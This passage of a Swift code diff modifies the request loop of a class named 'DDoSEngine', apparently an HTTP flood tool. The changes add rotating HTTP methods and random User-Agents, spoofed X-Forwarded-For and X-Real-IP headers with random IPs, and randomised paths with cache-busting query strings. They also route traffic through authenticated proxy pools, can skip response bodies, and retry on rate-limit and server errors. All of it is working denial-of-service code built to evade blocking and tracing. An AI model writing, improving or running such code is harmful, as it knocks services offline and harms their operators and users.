                 chosenMethod = ctx.rotateMethods.randomElement() ?? method
             } else { chosenMethod = method }
-            req.httpMethod = chosenMethod
-            req.httpBody = body
 
             var h = headers
             h["User-Agent"] = h["User-Agent"] ?? RandomUA.next()
-            if ctx.randomizeHeaders {
+            if ctx.randomizeHeaders, let host = baseURL.host {
                 h["X-Forwarded-For"] = RandomIPS.next()
                 h["X-Real-IP"] = RandomIPS.next()
-                h["X-Forwarded-Host"] = ctx.host
-                h["Referer"] = "https://\(ctx.host)/"
+                h["X-Forwarded-Host"] = host
+                h["Referer"] = "https://\(host)/"
             }
-            for (k, v) in h { req.setValue(v, forHTTPHeaderField: k) }
-            req.setValue("no-store", forHTTPHeaderField: "Cache-Control")
 
-            var comps = ctx.baseComponents
-            var modified = false
+            var comps = URLComponents(url: baseURL, resolvingAgainstBaseURL: false) ?? URLComponents()
+            if comps.path.isEmpty { comps.path = "/" }
             if !ctx.paths.isEmpty, ctx.paths != ["/"], let rp = ctx.paths.randomElement() {
-                comps.path = rp; modified = true
+                comps.path = rp
             }
             if ctx.randomizePath {
                 var items = comps.queryItems ?? []
                 items.append(URLQueryItem(name: "r", value: String(UUID().uuidString.prefix(10))))
-                comps.queryItems = items; modified = true
+                comps.queryItems = items
             }
-            if modified, let u = comps.url { req.url = u }
+            guard let finalURL = comps.url else {
+                ctx.limiter.release(); continue
+            }
+
+            var req = URLRequest(url: finalURL)
+            req.httpMethod = chosenMethod
+            req.httpBody = body
+            for (k, v) in h { req.setValue(v, forHTTPHeaderField: k) }
+            req.setValue("no-store", forHTTPHeaderField: "Cache-Control")
 
             let session = ctx.sessionCache.session(for: key) {
                 let c = ctx.baseConfig.copy() as! URLSessionConfiguration
                 if let proxy, let dict = proxy.connectionProxyDictionary {
                     c.connectionProxyDictionary = dict
                 }
-                return URLSession(configuration: c)
+                let delegate = ProxySessionDelegate(credUser: proxy?.username,
+                                                    credPass: proxy?.password,
+                                                    skipBody: ctx.skipBody)
+                return URLSession(configuration: c, delegate: delegate, delegateQueue: nil)
             }
 
+            var attempt = 0
+            var finalCode = 0
+            var finalBytes = 0
+            var finalMs = 0
+            var finalErr: DDoSErrorKind?
+            var finalVersion: String?
             let t0 = Date()
-            do {
-                let (data, resp) = try await session.data(for: req)
-                let ms = Int(Date().timeIntervalSince(t0) * 1000)
-                let code = (resp as? HTTPURLResponse)?.statusCode ?? 0
-                let ok = (200...399).contains(code)
-                if ok {
-                    if let proxy { ctx.pool.reportSuccess(proxy, latencyMs: ms) }
-                    if ctx.useAdaptive { ctx.limiter.report(success: true) }
-                    ctx.record(LogEntry(ts: Date(), method: chosenMethod,
-                                        path: req.url?.path ?? "/",
-                                        proxy: key, status: code, ms: ms,
-                                        bytes: data.count, error: nil),
-                               ok: true, bytes: data.count, ms: ms, err: nil)
-                } else {
-                    let kind: DDoSErrorKind = (400..<500).contains(code) ? .http4xx : .http5xx
-                    if let proxy { ctx.pool.reportFailure(proxy, hard: code >= 500) }
-                    if ctx.useAdaptive { ctx.limiter.report(success: false) }
-                    ctx.record(LogEntry(ts: Date(), method: chosenMethod,
-                                        path: req.url?.path ?? "/",
-                                        proxy: key, status: code, ms: ms,
-                                        bytes: data.count, error: kind.rawValue),
-                               ok: false, bytes: data.count, ms: ms, err: kind)
+            var cancelled = false
+
+            while attempt <= ctx.retryMax {
+                if Task.isCancelled { cancelled = true; break }
+                do {
+                    let result = try await execute(req: req, session: session)
+                    let ms = Int(Date().timeIntervalSince(t0) * 1000)
+                    let code = result.response?.statusCode ?? 0
+                    finalCode = code; finalBytes = result.bytes; finalMs = ms
+                    finalVersion = result.httpVersion
+                    if (200...399).contains(code) {
+                        finalErr = nil
+                        break
+                    } else if code == 429 {
+                        finalErr = .http429
+                        let retry = parseRetryAfter(result.response)
+                        if attempt < ctx.retryMax {
+                            let wait = min(retry ?? 0.5, 5)
+                            try? await Task.sleep(nanoseconds: UInt64(wait * 1_000_000_000))
+                        }
+                    } else if code >= 500 {
+                        finalErr = .http5xx
+                        if attempt < ctx.retryMax {
+                            let backoff = pow(2.0, Double(attempt)) * 0.1
+                            try? await Task.sleep(nanoseconds: UInt64(min(backoff, 2) * 1_000_000_000))
+                        }
+                    } else if code >= 400 {
+                        finalErr = .http4xx
+                        break
+                    } else {
+                        finalErr = .other
+                        break
+                    }
+                } catch {
+                    if Task.isCancelled { cancelled = true; break }
+                    let ms = Int(Date().timeIntervalSince(t0) * 1000)
+                    finalMs = ms; finalCode = 0; finalBytes = 0
+                    finalErr = classify(error)
+                    if attempt < ctx.retryMax {
+                        let backoff = pow(2.0, Double(attempt)) * 0.1
+                        try? await Task.sleep(nanoseconds: UInt64(min(backoff, 2) * 1_000_000_000))
+                    }
                 }
-            } catch is CancellationError {
-                return
-            } catch {
-                let ms = Int(Date().timeIntervalSince(t0) * 1000)
-                let kind = classify(error)
+                attempt += 1
+            }
+
+            ctx.limiter.release()
+            if cancelled { return }
+
+            let ok = finalErr == nil && (200...399).contains(finalCode)
+            if ok {
+                if let proxy { ctx.pool.reportSuccess(proxy, latencyMs: finalMs) }
+                if ctx.useAdaptive { ctx.limiter.report(success: true) }
+            } else {
                 if let proxy {
-                    let hard = (kind == .proxy || kind == .timeout || kind == .refused)
+                    let hard = (finalErr == .proxy || finalErr == .timeout || finalErr == .refused)
                     ctx.pool.reportFailure(proxy, hard: hard)
                 }
                 if ctx.useAdaptive { ctx.limiter.report(success: false) }
-                ctx.record(LogEntry(ts: Date(), method: chosenMethod,
-                                    path: req.url?.path ?? "/",
-                                    proxy: key, status: 0, ms: ms,
-                                    bytes: 0, error: kind.rawValue),
-                           ok: false, bytes: 0, ms: -1, err: kind)
             }
+            ctx.record(LogEntry(ts: Date(), method: chosenMethod,
+                                path: finalURL.path, proxy: key,
+                                status: finalCode, ms: finalMs, bytes: finalBytes,
+                                error: finalErr?.rawValue, httpVersion: finalVersion),
+                       ok: ok, bytes: finalBytes, ms: finalMs, err: finalErr)
         }
+    }
+
+    private nonisolated static func execute(req: URLRequest, session: URLSession)
+        async throws -> (response: HTTPURLResponse?, bytes: Int, httpVersion: String?) {
+        guard let delegate = session.delegate as? ProxySessionDelegate else {
+            throw NSError(domain: "Engine", code: -1)
+        }
+        let task = session.dataTask(with: req)
+        return try await withTaskCancellationHandler {
+            try await withCheckedThrowingContinuation { cont in
+                delegate.register(taskIdentifier: task.taskIdentifier) { resp, bytes, ver, err in
+                    if let err {
+                        cont.resume(throwing: err)
+                    } else {
+                        cont.resume(returning: (resp, bytes, ver))
+                    }
+                }
+                task.resume()
+            }
+        } onCancel: {
+            task.cancel()
+        }
+    }
+
+    private nonisolated static func parseRetryAfter(_ resp: HTTPURLResponse?) -> TimeInterval? {
+        guard let str = resp?.value(forHTTPHeaderField: "Retry-After") else { return nil }
+        if let s = TimeInterval(str) { return s }
+        let df = DateFormatter()
+        df.locale = Locale(identifier: "en_US_POSIX")
+        df.dateFormat = "EEE, dd MMM yyyy HH:mm:ss zzz"
+        if let d = df.date(from: str) { return max(0, d.timeIntervalSinceNow) }
+        return nil
     }
 
     private nonisolated static func classify(_ e: Error) -> DDoSErrorKind {
@@ -756,15 +1218,5 @@ final class DDoSEngine: ObservableObject {
             }
         }
         return .other
-    }
-}
-
-final class AtomicBox<T> {
-    private let lock = NSLock()
-    private var _value: T
-    init(_ v: T) { _value = v }
-    var value: T {
-        get { lock.lock(); let v = _value; lock.unlock(); return v }
-        set { lock.lock(); _value = newValue; lock.unlock() }
     }
 }
